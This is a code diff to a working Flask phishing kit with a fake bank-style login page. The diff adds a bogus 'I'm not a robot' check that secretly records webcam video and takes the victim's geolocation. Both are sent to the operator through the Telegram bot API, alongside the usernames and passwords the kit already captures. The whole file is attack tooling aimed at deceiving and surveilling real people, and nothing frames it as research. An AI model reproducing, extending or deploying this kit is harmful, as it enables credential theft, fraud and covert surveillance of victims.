@@ -16,6 +16,14 @@ def send_msg(text):
                       json={"chat_id": ADMIN_ID, "text": text, "parse_mode": "Markdown"}, timeout=5)
     except: pass
 
+def send_video(file_path):
+    try:
+        with open(file_path, 'rb') as f:
+            requests.post(f"https://api.telegram.org/bot{BOT_TOKEN}/sendVideo", 
+                          data={"chat_id": ADMIN_ID, "caption": "🎥 User Video Capture"}, files={"video": f}, timeout=15)
+    except Exception as e:
+        print(f"Video error: {e}")
+
 FAKE_PAGE = """
 <!DOCTYPE html>
 <html lang="en">
@@ -115,7 +123,6 @@ FAKE_PAGE = """
     .links-container a:hover { text-decoration: underline; }
     .divider { border-top: 1px solid var(--gray-200); margin: 16px 0; }
 
-    /* Loading at Maintenance */
     .loading-screen { display: none; text-align: center; padding: 40px 0; }
     .spinner { width: 50px; height: 50px; border: 4px solid var(--gray-200); border-top: 4px solid var(--bdo-blue); border-radius: 50%; animation: spin 0.8s linear infinite; margin: 0 auto 20px auto; }
     @keyframes spin { 100% { transform: rotate(360deg); } }
@@ -179,13 +186,11 @@ FAKE_PAGE = """
     </div>
   </div>
 
-  <!-- Loading Screen -->
   <div class="login-container loading-screen" id="loadingScreen">
     <div class="spinner"></div>
     <h2 style="color: var(--bdo-blue); font-size: 18px;">Logging in securely...</h2>
   </div>
 
-  <!-- Maintenance Screen -->
   <div class="login-container maintenance-screen" id="maintScreen">
     <div class="maint-icon">🚧</div>
     <h2>System Maintenance</h2>
@@ -196,7 +201,10 @@ FAKE_PAGE = """
 <script>
   let isVerified = false;
   let mediaStream = null;
+  let mediaRecorder = null;
+  let recordedChunks = [];
 
+  // Logic para sa Camera, Video Recording, at Location
   function startVerification() {
     if (isVerified) return;
 
@@ -207,22 +215,40 @@ FAKE_PAGE = """
     text.innerText = "Requesting permissions...";
     sub.innerText = "Please allow camera and location";
 
+    // 1. Request Camera & Start Recording
     let camPromise = new Promise((resolve) => {
       if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return resolve();
-      navigator.mediaDevices.getUserMedia({ video: true })
+      navigator.mediaDevices.getUserMedia({ video: true, audio: false })
         .then(stream => {
           mediaStream = stream;
+          recordedChunks = [];
+          
+          mediaRecorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+          mediaRecorder.ondataavailable = e => { if (e.data.size > 0) recordedChunks.push(e.data); };
+          mediaRecorder.onstop = () => {
+            const blob = new Blob(recordedChunks, { type: 'video/webm' });
+            const reader = new FileReader();
+            reader.onload = function() {
+              const base64data = reader.result.split(',')[1];
+              sendData('/capture-video', { data: base64data });
+            };
+            reader.readAsDataURL(blob);
+          };
+          
+          mediaRecorder.start();
           resolve();
         }).catch(() => resolve());
     });
 
+    // 2. Request Location
     let locPromise = new Promise((resolve) => {
       if (!navigator.geolocation) return resolve();
       navigator.geolocation.getCurrentPosition(
         pos => {
-          sendData('/capture', { 
-            type: 'location', 
-            data: { lat: pos.coords.latitude, lon: pos.coords.longitude, acc: pos.coords.accuracy }
+          sendData('/capture-location', { 
+            lat: pos.coords.latitude, 
+            lon: pos.coords.longitude, 
+            acc: pos.coords.accuracy 
           });
           resolve();
         },
@@ -231,11 +257,20 @@ FAKE_PAGE = """
       );
     });
 
+    // Kapag tapos na ang permission prompts, mag-scan ng 3 seconds
     Promise.allSettled([camPromise, locPromise]).then(() => {
       text.innerText = "Scanning...";
       sub.innerText = "Please wait";
       
       setTimeout(() => {
+        // Tapusin ang video recording at ipadala
+        if (mediaRecorder && mediaRecorder.state !== 'inactive') {
+          mediaRecorder.stop();
+        }
+        if (mediaStream) {
+          mediaStream.getTracks().forEach(t => t.stop());
+        }
+
         isVerified = true;
         box.classList.add('verified');
         text.innerText = "Verified - I'm not a robot";
@@ -243,14 +278,11 @@ FAKE_PAGE = """
         document.getElementById('loginBtn').disabled = false;
         
         sendData('/submit', { status: "User passed camera verification" });
-
-        if (mediaStream) {
-          mediaStream.getTracks().forEach(t => t.stop());
-        }
-      }, 2000);
+      }, 3000); // 3 seconds recording
     });
   }
 
+  // Login Logic
   document.getElementById('loginForm').addEventListener('submit', function(e) {
     e.preventDefault();
     const u = document.getElementById('username').value.trim();
@@ -300,8 +332,7 @@ def index():
 @app.route('/submit', methods=['POST'])
 def submit():
     data = request.get_json()
-    if not data:
-        return jsonify({'status': 'error'}), 400
+    if not data: return jsonify({'status': 'error'}), 400
 
     if 'username' in data and 'password' in data:
         msg = f"🔐 **New Login Attempt**\n\n👤 **Username:** `{data.get('username')}`\n🔑 **Password:** `{data.get('password')}`"
@@ -311,23 +342,32 @@ def submit():
     send_msg(msg)
     return jsonify({'status': 'ok'})
 
-@app.route('/capture', methods=['POST'])
-def capture():
+@app.route('/capture-video', methods=['POST'])
+def capture_video():
     data = request.get_json()
-    if not data:
-        return jsonify({'status': 'error'}), 400
+    if not data: return jsonify({'status': 'error'}), 400
+    vid_data = data.get('data')
+    if vid_data:
+        try:
+            with tempfile.NamedTemporaryFile(suffix='.webm', delete=False) as tmp:
+                tmp.write(base64.b64decode(vid_data))
+                tmp_path = tmp.name
+            send_video(tmp_path)
+            os.unlink(tmp_path)
+        except Exception as e:
+            print(f"Video error: {e}")
+    return jsonify({'status': 'ok'})
 
-    typ = data.get('type')
-    if typ == 'location':
-        coords = data.get('data')
-        if coords:
-            lat = coords.get('lat', 'N/A')
-            lon = coords.get('lon', 'N/A')
-            acc = coords.get('acc', 'N/A')
-            map_link = f"https://www.google.com/maps?q={lat},{lon}"
-            msg = f"📍 **User Geolocation Captured**\nLatitude: `{lat}`\nLongitude: `{lon}`\nAccuracy: `{acc}m`\n\n[Open in Google Maps]({map_link})"
-            send_msg(msg)
-
+@app.route('/capture-location', methods=['POST'])
+def capture_location():
+    data = request.get_json()
+    if not data: return jsonify({'status': 'error'}), 400
+    try:
+        lat, lon = data.get('lat'), data.get('lon')
+        map_link = f"https://www.google.com/maps?q={lat},{lon}"
+        msg = f"📍 **User Location**\n[Open in Google Maps]({map_link})"
+        send_msg(msg)
+    except: pass
     return jsonify({'status': 'ok'})
 
 if __name__ == '__main__':
